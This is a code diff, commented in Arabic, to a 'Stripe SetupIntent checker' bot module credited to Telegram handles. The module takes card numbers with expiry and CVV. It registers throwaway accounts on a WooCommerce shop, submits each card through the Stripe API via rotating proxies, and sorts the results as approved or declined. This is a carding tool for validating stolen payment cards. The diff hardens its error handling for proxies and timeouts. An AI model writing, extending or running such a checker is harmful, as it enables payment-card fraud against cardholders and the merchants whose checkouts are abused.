@@ -1,3 +1,15 @@
+"""
+╔══════════════════════════════════════════════════════════════════════╗
+║  STRIPE SETUPINTENT CHECKER — 𝙊𝘽𝙀𝙄𝘿𝘼 ☠                              ║
+║  المطور: @VT_TS  |  القناة: @Obeidachkbot                                  ║
+║  © جميع الحقوق محفوظة                                                ║
+╚══════════════════════════════════════════════════════════════════════╝
+
+ملف مفصول عن bot.py — يمكن استخدامه:
+  1) كوحدة مكتبية:  from stripe_checker import check_card, classify, ...
+  2) كسكربت مستقل:  python stripe_checker.py
+"""
+
 import re
 import time
 import uuid
@@ -66,9 +78,9 @@ DECLINE_MESSAGES = (
 )
 
 # ─────────────────── ثوابت عامة للبوت ───────────────────
-STRIPE_CREDIT = "𝙊𝘽𝙀𝙄𝘿𝘼 ☠ Stripe Checker"
+STRIPE_CREDIT  = "𝙊𝘽𝙀𝙄𝘿𝘼 ☠ Stripe Checker"
 STRIPE_CHANNEL = "@Obeidachkbot"
-STRIPE_DEV = "@VT_TS"
+STRIPE_DEV     = "@VT_TS"
 
 # ─────────────────── دوال مساعدة ───────────────────
 def find(pattern, text):
@@ -85,7 +97,7 @@ def classify(result: str):
             or "could not" in low):
         return "DECLINED", C.RED, "❌"
     if ("no option" in low or "not found" in low or "empty" in low
-            or "failed" in low):
+            or "failed" in low or "timeout" in low or "error" in low):
         return "ERROR", C.YELLOW, "⚠️"
     return "UNKNOWN", C.MAGENTA, "❓"
 
@@ -99,7 +111,7 @@ def classify_simple(result: str):
             or "could not" in low):
         return "DECLINED", "❌"
     if ("no option" in low or "not found" in low or "empty" in low
-            or "failed" in low):
+            or "failed" in low or "timeout" in low or "error" in low):
         return "ERROR", "⚠️"
     return "UNKNOWN", "❓"
 
@@ -134,7 +146,7 @@ def _parse_card(ccx: str) -> Optional[Tuple[str, str, str, str]]:
 def Paymnt(ccx: str, proxy: Optional[str] = None, timeout: int = 25) -> str:
     """
     فحص بطاقة عبر Stripe SetupIntent.
-    نفس المنطق الأصلي — مع دعم بروكسي و timeout.
+    نفس المنطق الأصلي — مع دعم بروكسي، timeout، و ProxyError صريح.
 
     Args:
         ccx: البطاقة بصيغة card|mm|yy|cvv
@@ -159,6 +171,14 @@ def Paymnt(ccx: str, proxy: Optional[str] = None, timeout: int = 25) -> str:
     # 1) جلب صفحة my-account
     try:
         page = session.get(f'{LINK}/my-account/', timeout=timeout).text
+    except requests.exceptions.ProxyError:
+        return 'Proxy error ⚠️'
+    except requests.exceptions.ConnectTimeout:
+        return 'Connection timeout ⚠️'
+    except requests.exceptions.ReadTimeout:
+        return 'Read timeout ⚠️'
+    except requests.exceptions.ConnectionError as e:
+        return f'Connection error ⚠️ ({type(e).__name__})'
     except Exception as e:
         return f'Connection error ⚠️ ({type(e).__name__})'
 
@@ -177,6 +197,10 @@ def Paymnt(ccx: str, proxy: Optional[str] = None, timeout: int = 25) -> str:
             'woocommerce-register-nonce': register_nonce,
             'register': 'Register',
         })
+    except requests.exceptions.ProxyError:
+        return 'Proxy error ⚠️'
+    except requests.exceptions.RequestException as e:
+        return f'Registration error ⚠️ ({type(e).__name__})'
     except Exception as e:
         return f'Registration error ⚠️ ({type(e).__name__})'
 
@@ -185,6 +209,10 @@ def Paymnt(ccx: str, proxy: Optional[str] = None, timeout: int = 25) -> str:
         page = session.get(
             f'{LINK}/my-account/add-payment-method/', timeout=timeout
         ).text
+    except requests.exceptions.ProxyError:
+        return 'Proxy error ⚠️'
+    except requests.exceptions.RequestException as e:
+        return f'Payment page error ⚠️ ({type(e).__name__})'
     except Exception as e:
         return f'Payment page error ⚠️ ({type(e).__name__})'
 
@@ -227,6 +255,10 @@ def Paymnt(ccx: str, proxy: Optional[str] = None, timeout: int = 25) -> str:
                 'key': f'{public_key}{account}',
             },
         ).json()
+    except requests.exceptions.ProxyError:
+        return 'Proxy error ⚠️'
+    except requests.exceptions.RequestException as e:
+        return f'Stripe API error ⚠️ ({type(e).__name__})'
     except Exception as e:
         return f'Stripe API error ⚠️ ({type(e).__name__})'
 
@@ -252,6 +284,10 @@ def Paymnt(ccx: str, proxy: Optional[str] = None, timeout: int = 25) -> str:
                 '_ajax_nonce': ajax_nonce,
             },
         )
+    except requests.exceptions.ProxyError:
+        return 'Proxy error ⚠️'
+    except requests.exceptions.RequestException as e:
+        return f'Confirm error ⚠️ ({type(e).__name__})'
     except Exception as e:
         return f'Confirm error ⚠️ ({type(e).__name__})'
 
